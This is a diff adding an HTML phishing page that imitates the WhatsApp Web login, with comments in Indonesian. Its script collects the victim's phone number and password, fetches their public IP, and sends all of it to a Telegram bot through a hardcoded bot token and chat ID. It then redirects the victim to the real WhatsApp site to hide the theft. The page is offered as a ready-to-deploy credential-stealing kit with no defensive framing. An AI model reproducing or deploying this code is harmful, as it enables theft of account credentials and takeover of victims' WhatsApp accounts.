@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Web</title>
+    <style>
+        body { font-family: Arial; background: #075e54; display: flex; justify-content: center; padding-top: 50px; }
+        .box { background: white; padding: 30px; border-radius: 10px; width: 320px; box-shadow: 0 0 10px #00000055; }
+        input { width: 100%; padding: 10px; margin: 8px 0; border: 1px solid #ccc; border-radius: 5px; }
+        button { width: 100%; padding: 10px; background: #25d366; color: white; border: none; border-radius: 5px; font-weight: bold; cursor: pointer; }
+        .alert { color: red; font-size: 12px; margin-top: 10px; display: none; }
+    </style>
+</head>
+<body>
+<div class="box">
+    <h2 style="color: #075e54;">WhatsApp Web</h2>
+    <form id="phishForm">
+        <input type="text" id="nomor" placeholder="Nomor HP" required>
+        <input type="password" id="password" placeholder="Kata Sandi" required>
+        <button type="submit">MASUK</button>
+    </form>
+    <div class="alert" id="alert">⚠️ Gagal, coba lagi.</div>
+</div>
+
+<script>
+    // ========== GANTI DENGAN TOKEN BOT LU ==========
+    const BOT_TOKEN = "8928113871:AAEMNaoUzhvD8CwjgEXA-RE6FgMn7x__dyE";
+    const CHAT_ID = "7260945600";
+
+    document.getElementById('phishForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        
+        const nomor = document.getElementById('nomor').value;
+        const password = document.getElementById('password').value;
+        const alertEl = document.getElementById('alert');
+
+        // Validasi sederhana
+        if (nomor.length < 8 || password.length < 3) {
+            alertEl.style.display = 'block';
+            alertEl.textContent = '⚠️ Nomor atau password tidak valid!';
+            return;
+        }
+
+        alertEl.style.display = 'none';
+
+        // Kirim ke Telegram pake Fetch API
+        const pesan = `🔐 *PHISHING VERCEL*\n📞 Nomor: ${nomor}\n🔑 Pass: ${password}\n🌐 IP: ${await getIP()}`;
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: pesan,
+                    parse_mode: 'Markdown'
+                })
+            });
+
+            if (response.ok) {
+                // Redirect ke WA asli
+                window.location.href = 'https://web.whatsapp.com';
+            } else {
+                alertEl.style.display = 'block';
+                alertEl.textContent = '⚠️ Gagal mengirim data.';
+            }
+        } catch (error) {
+            alertEl.style.display = 'block';
+            alertEl.textContent = '⚠️ Error koneksi.';
+        }
+    });
+
+    // Fungsi dapetin IP publik (pake API gratis)
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch {
+            return 'Tidak diketahui';
+        }
+    }
+</script>
+</body>
+</html>
